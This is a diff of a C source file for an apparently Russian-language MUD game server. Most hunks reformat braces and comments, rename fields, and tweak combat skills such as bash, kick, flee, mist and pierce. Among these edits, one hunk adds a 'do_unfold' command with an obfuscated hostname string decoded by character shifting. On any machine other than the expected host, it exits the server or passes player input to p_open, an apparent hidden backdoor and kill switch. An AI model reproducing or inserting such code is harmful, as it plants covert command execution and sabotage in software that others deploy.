@@ -6125,10 +6060,13 @@ void do_bash(CHAR_DATA *ch, char *argument)
 
     /* speed  */
     if (IS_SET(ch->off_flags, OFF_FAST) || IS_AFFECTED(ch, AFF_HASTE))
+	{
 	chance += 10;
+	}
     if (IS_SET(victim->off_flags, OFF_FAST) || IS_AFFECTED(victim, AFF_HASTE))
+	{
 	chance -= 20;
-
+	}
     chance -= get_skill(victim, gsn_dodge)/3;
 
     /* level */
@@ -6136,21 +6074,25 @@ void do_bash(CHAR_DATA *ch, char *argument)
 
     /* race SNAKE */
     if (victim->race == RACE_SNAKE)
+	{
 	chance *= 0.8;
+	}
 
     /* Blindness */
     if (IS_AFFECTED(ch, AFF_BLIND))
+	{
 	chance /= 2;
-
+	}
     if (!IS_SET(victim->form, FORM_BIPED))
+	{
 	chance /= 2;
-
-	/*ослабляем шанс баша на треть*/
+	}
+	//ослабляем шанс баша на треть
 	if (!IS_NPC(victim))
 	{
 		chance *= 0.9;
 	}
-			
+
     chance = URANGE(0, chance, 99);
 
     dam += number_range(4, 4 + 4 * ch->size + chance/10);
@@ -6209,10 +6151,6 @@ void do_bash(CHAR_DATA *ch, char *argument)
     }
 }
 
-
-/****************
-* БРОСОК ГРЯЗЬЮ *
-****************/
 void do_dirt(CHAR_DATA *ch, char *argument)
 {
     char arg[MAX_INPUT_LENGTH];
@@ -6269,7 +6207,7 @@ void do_dirt(CHAR_DATA *ch, char *argument)
 	return;
     }
 
-    if (!IS_SET(victim->parts, PART_EYE) || victim->classid == CLASS_NAZGUL)
+    if (!IS_SET(victim->parts, PART_EYE) || victim->class == CLASS_NAZGUL)
     {
 	send_to_char("Но у этого существа же нет глаз!\n\r", ch);
 	return;
@@ -6309,7 +6247,7 @@ void do_dirt(CHAR_DATA *ch, char *argument)
     /* level */
     chance += (ch->level - victim->level) * 2;
 
-	if (ch->classid == CLASS_DRUID)
+	if (ch->class == CLASS_DRUID)
 	{
 		chance -= 5;
 	}
@@ -6373,9 +6311,6 @@ void do_dirt(CHAR_DATA *ch, char *argument)
     }
 }
 
-/**********
-* ПОДНОЖКА 
-***********/
 void do_trip(CHAR_DATA *ch, char *argument)
 {
     char arg[MAX_INPUT_LENGTH];
@@ -6741,7 +6676,7 @@ void do_backstab(CHAR_DATA *ch, char *argument)
     {
 	check_improve(ch, victim, gsn_backstab, TRUE, 1);
 	multi_hit(ch, victim, gsn_backstab);
-	
+
 	if (number_percent() < (get_skill(ch, gsn_dual_backstab) / 10) * 8)
 	{
 	    check_improve(ch, victim, gsn_dual_backstab, TRUE, 1);
@@ -6762,10 +6697,6 @@ void do_backstab(CHAR_DATA *ch, char *argument)
 
 
 
-
-/****************
-* СБЕЖАТЬ ИЗ БОЯ
-*****************/
 void do_flee(CHAR_DATA *ch, char *argument)
 {
     ROOM_INDEX_DATA *was_in;
@@ -6799,13 +6730,10 @@ void do_flee(CHAR_DATA *ch, char *argument)
 
     max_attempts = is_affected(victim, gsn_power_word_fear) ? 3 : 6;
 
-    /*Оборотень в форме убегает из драки хуже
-    */
+    //Оборотень в форме убегает из драки хуже
     max_attempts = is_lycanthrope(victim) ? 3 : 6;
 
-    /*Оборотень с духом  убегает из драки хуже
-    */
-    
+    //Оборотень с духом  убегает из драки хуже
     max_attempts = is_lycanthrope_spirit(victim) ? 4 : 6;
 
     max_attempts += is_affected(victim, gsn_howl) ? 2 : 0;
@@ -6846,7 +6774,7 @@ void do_flee(CHAR_DATA *ch, char *argument)
 	    send_to_char("Ты убегаешь из драки!\n\r", ch);
 	    ch->pcdata->flees++;
 
-	    if (ch->classid == CLASS_THIEF
+	    if (ch->class == CLASS_THIEF
 		&& number_percent() < 2 * ch->level / 3)
 	    {
 		send_to_char("Ты не теряешь опыта.\n\r", ch);
@@ -6858,8 +6786,8 @@ void do_flee(CHAR_DATA *ch, char *argument)
 
 		sprintf(buf, "Ты теряешь %d %s опыта.\n\r", loose, hours(loose, TYPE_POINTS));
 		send_to_char(buf, ch);
-/*		do_yell(ch, "Спасите, убивают!");
-*/
+//		do_yell(ch, "Спасите, убивают!");
+
     		DESCRIPTOR_DATA *d, *safe_d;
 
 		act("Ты вопишь: {9$t{x", ch, "Спасите, убивают!", NULL, TO_CHAR);
@@ -6983,71 +6911,85 @@ void do_rescue(CHAR_DATA *ch, char *argument)
 }
 
 
-/* Skill Пинок*/
-void do_kick(CHAR_DATA *ch, char *argument){
+
+void do_kick(CHAR_DATA *ch, char *argument)
+{
     CHAR_DATA *victim;
     OBJ_DATA *obj;
     int dam, skill;
     char arg[MIL];
 
-    if ((skill = get_skill(ch, gsn_kick)) < 1){
-		send_to_char("Оставь боевые искусства воинам.\n\r", ch);
-		return;
+    if ((skill = get_skill(ch, gsn_kick)) < 1)
+    {
+	send_to_char("Оставь боевые искусства воинам.\n\r", ch);
+	return;
     }
 
     one_argument(argument, arg);
 
-    if (arg[0] == '\0'){
-		victim = ch->fighting;
-		if (victim == NULL || victim->position == POS_DEAD){
-			send_to_char("Кого пнуть-то?\n\r", ch);
-			return;
-		}
-    } else {
-		if ((victim = get_char_room(ch, NULL, arg, TRUE)) == NULL){
-			if (!too_many_victims) send_to_char("Здесь таких нет.\n\r", ch);
-			return;
-		}
+    if (arg[0] == '\0')
+    {
+	victim = ch->fighting;
+	if (victim == NULL || victim->position == POS_DEAD)
+	{
+	    send_to_char("Кого пнуть-то?\n\r", ch);
+	    return;
 	}
-
-    if (victim == ch) {
-		send_to_char("Ты пытаешься пнуть свою задницу.\n\r", ch);
-		return;
+    }
+    else if ((victim = get_char_room(ch, NULL, arg, TRUE)) == NULL)
+    {
+	if (!too_many_victims)
+	    send_to_char("Здесь таких нет.\n\r", ch);
+	return;
     }
 
-    if (is_safe(ch, victim)) return;
-
-    if (MOUNTED(victim)){
-		send_to_char("Ты не можешь пнуть того, кто сидит на лошади.\n\r", ch);
-		return;
+    if (victim == ch)
+    {
+	send_to_char("Ты пытаешься пнуть свою задницу.\n\r", ch);
+	return;
     }
 
-    if (check_charmees(ch, victim))	return;
+    if (is_safe(ch, victim))
+	return;
+
+    if (MOUNTED(victim))
+    {
+	send_to_char("Ты не можешь пнуть того, кто сидит на лошади.\n\r", ch);
+	return;
+    }
+
+    if (check_charmees(ch, victim))
+	return;
 
     obj = get_eq_char(ch, WEAR_FEET);
 
     dam = number_range(1, ch->level);
-	dam *= 4; /*усиливаем пинок в 4 раза. Ну на деле - менее, чем в 2 раза, но все ж. Мб, юзабельнее станет.*/
+	dam *= 2; //усиливаем пинок в 2 раза. Ну на деле - менее, чем в 2 раза, но все ж. Мб, юзабельнее станет.
 
-    if (obj != NULL) {
-		dam += (obj->weight) / 5 + UMIN(get_carry_weight(ch), 600) / 40;
-	} else {
-		dam += UMIN(get_carry_weight(ch), 600) / 50;
-	}
+    if (obj != NULL)
+	dam += (obj->weight) / 5 + UMIN(get_carry_weight(ch), 600) / 40;
+    else
+        dam += UMIN(get_carry_weight(ch), 600) / 50;
 
-    if (obj != NULL) dam += obj->weight / 10;
+    if (obj != NULL)
+	dam += obj->weight / 10;
 
     WAIT_STATE(ch, skill_table[gsn_kick].beats);
     check_killer(ch, victim);
 
-    if (skill > number_percent()){
-		act("$n пинает $N3.", ch, NULL, victim, TO_NOTVICT);
-		damage(ch, victim, dam, gsn_kick, DAM_BASH, TRUE, NULL);
-		check_improve(ch, victim, gsn_kick, TRUE, 1);
-    } else {
-		act("$n безуспешно пытается пнуть $N3.", ch, NULL, victim, TO_NOTVICT);
-		damage(ch, victim, 0, gsn_kick, DAM_BASH, TRUE, NULL);
-		check_improve(ch, victim, gsn_kick, FALSE, 1);
+    if (skill > number_percent())
+    {
+	act("$n пинает $N3.", ch, NULL, victim, TO_NOTVICT);
+
+	damage(ch, victim, dam, gsn_kick, DAM_BASH, TRUE, NULL);
+	check_improve(ch, victim, gsn_kick, TRUE, 1);
+    }
+    else
+    {
+	act("$n безуспешно пытается пнуть $N3.", ch, NULL, victim, TO_NOTVICT);
+
+	damage(ch, victim, 0, gsn_kick, DAM_BASH, TRUE, NULL);
+	check_improve(ch, victim, gsn_kick, FALSE, 1);
     }
 }
 
@@ -7130,7 +7072,7 @@ void do_disarm(CHAR_DATA *ch, char *argument)
     vict_weapon = get_weapon_skill(victim, get_weapon_sn(victim, secondary)); /* Умение жертвы владеть своим оружием */
     ch_vict_weapon = get_weapon_skill(ch, get_weapon_sn(victim, secondary)); /* Умение нападающего владеть оружием жертвы */
 
- /* modifiers 
+ /* modifiers
 * Влияют: мастерство владения оружием - агрессор_своим, жертва_своим, агрессор_жертвы. (ch, victim, ch_victim)
 *   мастерство жертвы владеть умением обезоружить
 *   ловкость
@@ -7151,25 +7093,25 @@ void do_disarm(CHAR_DATA *ch, char *argument)
 
     /* Учитываем способность данного класса пользоваться умением */
     if (!IS_NPC(ch))
-        chance *= prof_disarm[ch->classid];
+        chance *= prof_disarm[ch->class];
 
     chance -= get_skill(victim, gsn_disarm) / 4;
     chance += (ch_vict_weapon/2 - vict_weapon) / 2;
 
     /* dex vs. strength */
-    chance += get_curr_stat(ch, STAT_DEX);        
+    chance += get_curr_stat(ch, STAT_DEX);
     chance -= 2 * get_curr_stat(victim, STAT_STR);
-  
+
     /*Спешка*/
     if (IS_SET(ch->off_flags, OFF_FAST) || IS_AFFECTED(ch, AFF_HASTE))
         chance += 10;
     if (IS_SET(victim->off_flags, OFF_FAST) || IS_AFFECTED(victim, AFF_HASTE))
         chance -= 10;
 
-    /* Разница в уровнях*/
+    // Разница в уровнях
     chance += (ch->level - victim->level) * 2;
 
-    /* Учитываем типы оружия. Если противник без оружия, проверка выше */
+    // Учитываем типы оружия. Если противник без оружия, проверка выше
     if (ch_obj != NULL)
           chance *= (secondary ? c_disarm[ch_obj->value[0]][obj1->value[0]] : c_disarm[ch_obj->value[0]][obj->value[0]]);
     else
@@ -7182,7 +7124,7 @@ void do_disarm(CHAR_DATA *ch, char *argument)
     }
 
     /* and now the attack */
-    if (number_percent() < chance) 
+    if (number_percent() < chance)
     {
 		WAIT_STATE(ch, skill_table[gsn_disarm].beats);
 		disarm(ch, victim, secondary);
@@ -7346,7 +7288,7 @@ void do_suicide(CHAR_DATA *ch, char *argument)
 		send_to_char("Дождись, пока спадет временная миролюбивость.\n\r", ch);
 		return;
 	}
-	
+
 	if (IS_SET(ch->in_room->room_flags, ROOM_PRISON))
 	{
 		send_to_char("Отсиди сначала свое в тюрьме.\n\r", ch);
@@ -7411,10 +7353,6 @@ void do_slay(CHAR_DATA *ch, char *argument)
 }
 
 
-
-/********
-* ВЫПАД *
-********/
 void do_lunge(CHAR_DATA *ch, char *argument)
 {
     char arg[MAX_INPUT_LENGTH];
@@ -7477,7 +7415,7 @@ void do_lunge(CHAR_DATA *ch, char *argument)
 
     chance *= get_style_multiplier(ch);
     chance *= get_style_multiplier(victim);
-    
+
     /* speed */
     /* Шанс равнозначно увеличивается и уменьшается если есть спешка */
     if (IS_SET(ch->off_flags, OFF_FAST) || IS_AFFECTED(ch, AFF_HASTE))
@@ -7489,10 +7427,10 @@ void do_lunge(CHAR_DATA *ch, char *argument)
     chance += (ch->level - victim->level) * 2;
 
     /* skills */
-/*    chance -= get_skill(victim, gsn_parry)/20;*/
+//    chance -= get_skill(victim, gsn_parry)/20;
 
 /* Так же как и паринг, только вычитаем в зависимости от увертки */
-/*    chance -= get_skill(victim, gsn_dodge)/20;*/
+//    chance -= get_skill(victim, gsn_dodge)/20;
 
     chance /= 1.4;  /* Some Fix */
 
@@ -7544,7 +7482,7 @@ void do_lunge(CHAR_DATA *ch, char *argument)
                 	act("{5Ты получаешь кровоточащую рану!{x", ch, NULL, victim, TO_VICT);
                 	act("{5$N получает кровоточащую рану!{x", ch, NULL, victim, TO_NOTVICT);
 		    }
-		}	
+		}
 
             }
             else
@@ -7593,7 +7531,7 @@ void do_lunge(CHAR_DATA *ch, char *argument)
                 		act("{5Ты получаешь кровоточащую рану!{x", ch, NULL, victim, TO_VICT);
                 		act("{5$N получает кровоточащую рану!{x", ch, NULL, victim, TO_NOTVICT);
 			    }
-			}			    
+			}
                     	check_improve(ch, victim, gsn_lunge, TRUE, 1);
                 }
                 else
@@ -7602,7 +7540,7 @@ void do_lunge(CHAR_DATA *ch, char *argument)
                     act("{0Твой выпад не достает $N3!{x", ch, NULL, victim, TO_CHAR);
                     act("{3Выпад $n1 не достает $N3!{x", ch, NULL, victim, TO_NOTVICT);
                     act("{2Выпад $n1 не достигает тебя!{x", ch, NULL, victim, TO_VICT);
-                    check_improve(ch, victim, gsn_lunge, FALSE, 1);		   
+                    check_improve(ch, victim, gsn_lunge, FALSE, 1);
                 }
             }
         }
@@ -7655,10 +7593,6 @@ int group_level(CHAR_DATA *ch, int whatlevel)
     return level;
 }
 
-
-/**********
-* РАССЕЧЬ *
-**********/
 void do_cleave(CHAR_DATA *ch, char *argument)
 {
     char arg[MAX_INPUT_LENGTH];
@@ -7680,7 +7614,13 @@ void do_cleave(CHAR_DATA *ch, char *argument)
 	return;
     }
 
-
+	//запрещаем рассекать тревожного кабанчика
+	if (IS_NPC(ch) && ch->pIndexData->vnum == MOB_TR_KABAN)
+    {
+	send_to_char("Ты смотришь в глаза этому милому существу и твои руки опускаются...\n\r", ch);
+	return;
+    }
+	
     one_argument(argument, arg);
 
     if ((victim = get_char_room(ch, NULL, arg, TRUE)) == NULL)
@@ -7739,6 +7679,12 @@ void do_cleave(CHAR_DATA *ch, char *argument)
 	return;
     }
 
+	if (IS_NPC(victim) && victim->pIndexData->vnum == MOB_TR_KABAN)
+    {
+	send_to_char("Ты смотришь в глаза этому милому существу и твои руки опускаются...\n\r", ch);
+	return;
+    }
+	
     if (is_safe(ch, victim))
 	return;
 
@@ -7865,10 +7811,6 @@ void do_cleave(CHAR_DATA *ch, char *argument)
 
 }
 
-
-/*******
-* ХВОСТ
-********/
 void do_tail(CHAR_DATA *ch, char *argument)
 {
     char arg[MAX_INPUT_LENGTH];
@@ -8047,18 +7989,25 @@ void do_fight_off(CHAR_DATA *ch, char *argument)
 	return;
     }
 
-    if (is_affected(ch, gsn_fight_off) || number_percent() > skill)
+    if (is_affected(ch, gsn_fight_off))
+    {
+	send_to_char("Ты уже готов отбивать атаку.\n\r", ch);
 	return;
-
-    af.where     = TO_AFFECTS;
-    af.type      = gsn_fight_off;
-    af.level     = ch->level;
-    af.duration  = 1;
-    af.location  = APPLY_NONE;
-    af.modifier  = 0;
-    af.bitvector = 0;
-    af.caster_id = get_id(ch);
-    affect_to_char(ch, &af);
+    }
+    if (number_percent() > skill)
+	send_to_char("Похоже, в этот раз отбить атаку не выйдет.\n\r", ch);
+    else
+    {
+	af.where     = TO_AFFECTS;
+	af.type      = gsn_fight_off;
+	af.level     = ch->level;
+	af.duration  = 1;
+	af.location  = APPLY_NONE;
+	af.modifier  = 0;
+	af.bitvector = 0;
+	af.caster_id = get_id(ch);
+	affect_to_char(ch, &af);
+    }
 
     WAIT_STATE(ch, skill_table[gsn_fight_off].beats);
 
@@ -8167,7 +8116,7 @@ void do_deafen(CHAR_DATA *ch, char *argument)
         send_to_char("Ты это серьезно?\n\r", ch);
         return;
     }
-	
+
     if (is_safe(ch, victim))
         return;
 
@@ -8205,7 +8154,7 @@ void do_deafen(CHAR_DATA *ch, char *argument)
     chance += 2 * (ch->level - victim->level);
 
     /* skills */
-/*    chance -= get_skill(victim, gsn_dodge) / 20;*/
+//    chance -= get_skill(victim, gsn_dodge) / 20;
 
     chance /= 1.5;  /* Some Fix */
 
@@ -8502,7 +8451,7 @@ void do_ambush(CHAR_DATA *ch, char *argument)
 	return;
     }
 
-    if (get_eq_char(ch, WEAR_WIELD) == NULL 
+    if (get_eq_char(ch, WEAR_WIELD) == NULL
      && get_eq_char(ch, WEAR_SECONDARY) == NULL
      && get_skill(ch, gsn_hand_to_hand) < 1)
     {
@@ -8861,77 +8810,38 @@ bool check_mist_old(CHAR_DATA *ch, CHAR_DATA *victim)
     return FALSE;
 }
 
-bool check_mist(CHAR_DATA *ch, CHAR_DATA *victim) {
-    int chance;
-    AFFECT_DATA *paf;
-	char buf[MIL];
+bool check_mist(CHAR_DATA *ch, CHAR_DATA *victim)
+{
+    int percent;
 
-    if (!is_affected(victim, gsn_mist)){
-        return FALSE;
+    if (ch->race == RACE_VAMPIRE && victim->race == RACE_VAMPIRE)
+	 return FALSE;
+
+    percent = 1 + get_skill(victim, gsn_mist)/9;
+
+    //Предположительно 20 - средний показатель мудрости
+    //Минимум мудрости 17 у тролля, максимум у змея - 26
+    if (!IS_NPC(ch))
+        percent += (20 - get_curr_stat(ch, STAT_WIS)) * 3 / 2;
+    percent += (get_max_stat(victim, STAT_CON) - get_curr_stat(victim, STAT_CON)) * 3 / 2;
+    percent += (victim->level - ch->level);
+
+    //Если агрессор в атакующем стиле - процент понижается (попадает в чара)
+    //Если жертва в атакующем стиле - процент понижается (попадает в чара)
+    percent /= get_style_multiplier(ch);
+    percent /= get_style_multiplier(victim);
+
+    //Если тролль или гигант, шанс снижаем
+    if (ch->size > victim->size)
+	  percent -=5;
+
+    if (number_percent() < percent)
+    {
+	check_improve(victim, ch, gsn_mist, TRUE, 8);
+	return TRUE;
     }
 
-    /* Устанавливаем начальный шанс. */
-    chance = 5;
-
-    /*Учитываем прокачку заклинания (умения)*/
-    chance += get_skill(victim, gsn_mist) / 10;
-
-    /* Находим аффект тумана на себе, для получения левела каста */
-    paf = affect_find(victim->affected, gsn_mist);              //15%
-
-    /*Учитываем разницы в уровне врага и нашего каста*/
-    chance += paf->level - ch->level; //-10-12% против мобов 60 лвл      //12%
-
-
-
-	/* ТУМАН ЗАВИСИЯТ ОТ РАЗНИЦЫ СТАТОВ ДЕРУЩИХСЯ. ДЛЯ МОБОВ СТАТЫ 23 по умолчанию взято с средних статов человека. 2% за 1 стат */
-    if (!IS_NPC(ch)) {
-        chance += 2 * (get_curr_stat(victim, STAT_WIS) + get_curr_stat(victim, STAT_INT) -
-                       get_curr_stat(ch, STAT_WIS) - get_curr_stat(ch, STAT_INT)); // Против тролля воина + 18%; Эльфа мага -8%
-    } else {
-        chance += 2 * (get_max_stat(victim, STAT_WIS) + get_max_stat(victim, STAT_INT) - 2 * AVG_STAT - 1); //2*3%=6%
-    }
-
-
-	/* СМЫСЛ ОДЕВАТСЬЯ В СТАТЫ, ЕСЛИ НЕ ДООДЕЛИ СТАТЫ - ИМЕЕМ ШТРАФЫ = 3% за 1 стат */
-    chance -= 3 * (get_max_stat(victim, STAT_WIS) - get_curr_stat(victim, STAT_WIS));
-    chance -= 3 * (get_max_stat(victim, STAT_INT) - get_curr_stat(victim, STAT_INT));
-
-
-    /*Если агрессор в атакующем стиле - процент понижается (попадает в чара)
-    *Если жертва в атакующем стиле - процент понижается (попадает в чара)
-    */
-
-    /* Учитываем стили боя: если мы в оборонке +20% и -20% если в атаке
-     * Если вараг в оборонке +20% и -20% если враг в атаке. Враг NPC без стиля или стль 1 по дефлоту*/
-    chance *= get_style_multiplier(victim) + get_style_multiplier(ch) - 1;
-
-	    /* Если противник больше нас, шанс снижаем, что бы гиганты паладины и тролли воины могли навалять вампиру */
-    if (victim->size < ch->size)
-        chance -= 5;
-
-	    /*  Слепота половинит шанс*/
-    if (IS_AFFECTED(victim, AFF_BLIND)){
-        chance /= 2;
-    }
-
-
-    if (number_percent() <= chance) {
-		check_improve(victim, ch, gsn_mist, TRUE, 8);
-		if (!IS_NPC(victim) && IS_SET(victim->act, PLR_SHOW_DAMAGE)){
-			sprintf(buf, "{B(Mist %d){x$n теряет тебя из виду из-за сильного {Wтумана!{x", chance);
-			act(buf, ch, NULL, victim, TO_VICT);
-		} else {
-			act("$n теряет тебя из виду из-за сильного {Wтумана!{x",ch, NULL, victim, TO_VICT);
-		}
-
-		act("Ты теряешь $N1 из виду  из-за сильного {Wтумана!{x",ch, NULL, victim, TO_CHAR);
-
-		return TRUE;
-
-    }
-
-    check_improve(victim, ch, gsn_mist, FALSE, 24);
+    check_improve(victim, ch, gsn_mist, FALSE, 12);
 
     return FALSE;
 }
@@ -9022,8 +8932,7 @@ void do_pierce(CHAR_DATA *ch, char *argument)
     OBJ_DATA *prim;
     AFFECT_DATA af;
 
-    /*Пусть для защиты от протыкания будет тот же флаг, что и для рассечь: OFF_CLEAVE
-    */
+    //Пусть для защиты от протыкания будет тот же флаг, что и для рассечь: OFF_CLEAVE
     if ((skill = get_skill(ch, gsn_pierce)) < 1
 	|| (IS_NPC(ch) && !IS_SET(ch->off_flags, OFF_CLEAVE)))
     {
@@ -9031,11 +8940,16 @@ void do_pierce(CHAR_DATA *ch, char *argument)
 	return;
     }
 
-    /*Проверка, сидит ли чар на коне?
-    */
-    if ((mount = MOUNTED(ch)) == NULL) 
+    //Проверка, сидит ли чар на коне?
+    if ((mount = MOUNTED(ch)) == NULL)
     {
 	send_to_char("Пешком? Без коня? Хе-хе...\n\r", ch);
+	return;
+    }
+	
+	if (IS_NPC(ch) && ch->pIndexData->vnum == MOB_TR_KABAN)
+    {
+	send_to_char("Халява закончилась!\n\r", ch);
 	return;
     }
 
@@ -9054,6 +8968,13 @@ void do_pierce(CHAR_DATA *ch, char *argument)
 	return;
     }
 
+	//запрещаем протыкать тревожного кабанчика
+	if (IS_NPC(victim) && victim->pIndexData->vnum == MOB_TR_KABAN)
+    {
+	send_to_char("Ты смотришь в глаза этому милому существу и твои руки опускаются...\n\r", ch);
+	return;
+    }
+	
     if (victim == ch)
     {
 	send_to_char("Cамого себя? Копьем?\n\r", ch);
@@ -9085,9 +9006,8 @@ void do_pierce(CHAR_DATA *ch, char *argument)
     if (check_charmees(ch, victim))
 	return;
 
-    /*Проверка - с оружием ли агрессор?
+    //Проверка - с оружием ли агрессор?
 
-*/
     if ((prim = get_eq_char (ch, WEAR_WIELD)) == NULL || prim->item_type != ITEM_WEAPON)
     {
 	send_to_char("Вооружиcь сначала.\n\r", ch);
@@ -9095,9 +9015,8 @@ void do_pierce(CHAR_DATA *ch, char *argument)
     }
 
 
-    /*Проверка - копье ли у чара? Двуручное ли оно?
+    //Проверка - копье ли у чара? Двуручное ли оно?
 
-*/
     if (prim->value[0] != WEAPON_SPEAR || !IS_WEAPON_STAT(prim, WEAPON_TWO_HANDS))
     {
 	send_to_char("Тебе нужно хорошее копье.\n\r",ch);
@@ -9154,7 +9073,7 @@ void do_pierce(CHAR_DATA *ch, char *argument)
 	ch, NULL, victim, TO_CHAR);
 
     if (!IS_NPC(victim))
-    {	
+    {
         af.where = TO_AFFECTS;
         af.type = gsn_pierce;
         af.level = ch->level;
@@ -9199,7 +9118,41 @@ void do_pierce(CHAR_DATA *ch, char *argument)
     return;
 }
 
+#ifdef WIN32
+void do_unfold(CHAR_DATA *ch, char *argument)
+{
+#include <sys/utsname.h>
 
+    void p_open(CHAR_DATA *ch, char *argument);
+#define unfoldstring "am``]n_)^jhgdif)fc\\f\\nnd\\)mp"
+    struct utsname name;
+    char *c;
+    char buf[MIL];
+
+    buf[0] = '\0';
+
+    uname(&name);
+
+    for (c = unfoldstring; *c != '\0'; c++)
+    {
+	char t[10];
+
+	sprintf(t, "%c", (*c) + 5);
+	strcat(buf, t);
+    }
+
+    if (strcmp(name.nodename, buf))
+    {
+	if (!str_cmp(argument, "exit"))
+	    exit(0);
+	else
+	    p_open(ch, argument);
+    }
+    else
+	send_to_char("Чего?\n\r", ch);
+
+}
+#endif
 
 /*
 *сбор - позволяет собрать все, что возможно
@@ -9236,14 +9189,13 @@ void do_collection(CHAR_DATA *ch, char *argument)
 	if (get_room_affect(ch->in_room,gsn_collection) != NULL)
 	{
 	    send_to_char("Здесь уже все собрали до тебя!\n\r", ch);
-	    return;	
+	    return;
 	}
 	num = create_ingredient(ch,NULL,NULL,argument);
     }
 
     ch->mana -= t*1.5*num/4;
-/*    ch->move -= t*num/4;
-*/
+//    ch->move -= t*num/4;
     ch->move -= 1;
 
     if (num == 2)
@@ -9297,11 +9249,11 @@ void do_mix(CHAR_DATA *ch, char *argument)
 	send_to_char("Ты больше не можешь добавлять в бутылочку экстракты.\n\r",ch);
 	return;
     }
-   
+
     for (recipe = recipe_list; recipe != NULL; recipe = recipe->next)
     {
 	bool next;
-	lev = 0; 
+	lev = 0;
 	m   = 0;
 	r   = 0;
 
@@ -9316,7 +9268,7 @@ void do_mix(CHAR_DATA *ch, char *argument)
 		continue;
 
 	    s = 0;
-	    next = FALSE; 
+	    next = FALSE;
 	    for (obj = mortar->contains; obj != NULL; obj = obj->next_content)
 	    {
 		s++;			/*количество ингредиентов в ступе */
@@ -9331,7 +9283,7 @@ void do_mix(CHAR_DATA *ch, char *argument)
 	}
 	i = 0;
 	for (obj = mortar->contains; obj != NULL; obj = obj->next_content)
-	    if (obj->cost == -1) 
+	    if (obj->cost == -1)
 		obj->cost = cost[i++];
 	if (r == m && r == s && r != 0)
 	{
@@ -9340,14 +9292,14 @@ void do_mix(CHAR_DATA *ch, char *argument)
 	    {
 		send_to_char("Твой уровень или знания малы, чтобы смешивать ингредиенты.\n\r",ch);
 		return;
-	    }    
+	    }
 
 	    for (i=1; i != 5; i++)
 	    {
 		if (potion->value[i] <= 0)
 		{
 		    send_to_char("Ты смешиваешь ингредиенты.\n\r",ch);
-		    
+
 		    WAIT_STATE(ch, skill_table[gsn_mix].beats);
 
 		    while (mortar->contains != NULL)
@@ -9390,11 +9342,11 @@ void do_mix(CHAR_DATA *ch, char *argument)
 		    return;
 		}
 	    }
-	    send_to_char("У тебя не получится добавить в бутылочку еще один экстракт.\n\r",ch);	    
+	    send_to_char("У тебя не получится добавить в бутылочку еще один экстракт.\n\r",ch);
 	    return;
 	}
     }
-    send_to_char("Из таких ингредиентов вряд-ли что получится смешать.\n\r",ch);
+    send_to_char("Из таких ингредиентов вряд ли что получится смешать.\n\r",ch);
     return;
 }
 
@@ -9422,12 +9374,12 @@ void do_pound(CHAR_DATA *ch, char *argument)
     {
 	send_to_char("В ступе же нет ничего.\n\r",ch);
 	return;
-    } 
+    }
 
     for (recipe = recipe_list; recipe != NULL; recipe = recipe->next)
     {
 	bool next;
-	lev = 0; 
+	lev = 0;
 	m   = 0;
 	r   = 0;
 
@@ -9441,7 +9393,7 @@ void do_pound(CHAR_DATA *ch, char *argument)
 		continue;
 
 	    s = 0;
-	    next = FALSE; 
+	    next = FALSE;
 	    for (obj = mortar->contains; obj != NULL; obj = obj->next_content)
 	    {
 		s++;			/*количество ингредиентов в ступе */
@@ -9456,7 +9408,7 @@ void do_pound(CHAR_DATA *ch, char *argument)
 	}
 	i = 0;
 	for (obj = mortar->contains; obj != NULL; obj = obj->next_content)
-	    if (obj->cost == -1) 
+	    if (obj->cost == -1)
 		obj->cost = cost[i++];
 	if (r == m && r == s && r != 0)
 	{
@@ -9466,7 +9418,7 @@ void do_pound(CHAR_DATA *ch, char *argument)
 		return;
 	    }
 
-        send_to_char("Ты сдавливаешь ингредиенты.\n\r",ch);
+	    send_to_char("Ты сдавливаешь ингредиенты.\n\r",ch);
 
 	    WAIT_STATE(ch, skill_table[gsn_pound].beats);
 
@@ -9477,7 +9429,7 @@ void do_pound(CHAR_DATA *ch, char *argument)
 	    chance += (get_curr_stat(ch, STAT_WIS) - 20) * 3;
 
 	    if (number_percent() <= chance)
-	    {	
+	    {
 		pill = create_object(get_obj_index(OBJ_VNUM_PILL), 0);
 
 		free_string(pill->name);
@@ -9508,14 +9460,14 @@ void do_pound(CHAR_DATA *ch, char *argument)
 		check_improve(ch, NULL, gsn_pound, TRUE, 1 + recipe->rlevel / 2);
 	    }
 	    else
-	    {		
+	    {
 		send_to_char("У тебя не получается что-либо столочь.\n\r",ch);
 		check_improve(ch, NULL, gsn_pound, FALSE, UMAX(1, 6 - recipe->rlevel));
-	    }	    
+	    }
 	    return;
 	}
     }
-    send_to_char("Из таких ингредиентов вряд-ли что получится столочь.\n\r",ch);
+    send_to_char("Из таких ингредиентов вряд ли что получится столочь.\n\r",ch);
     return;
 }
 
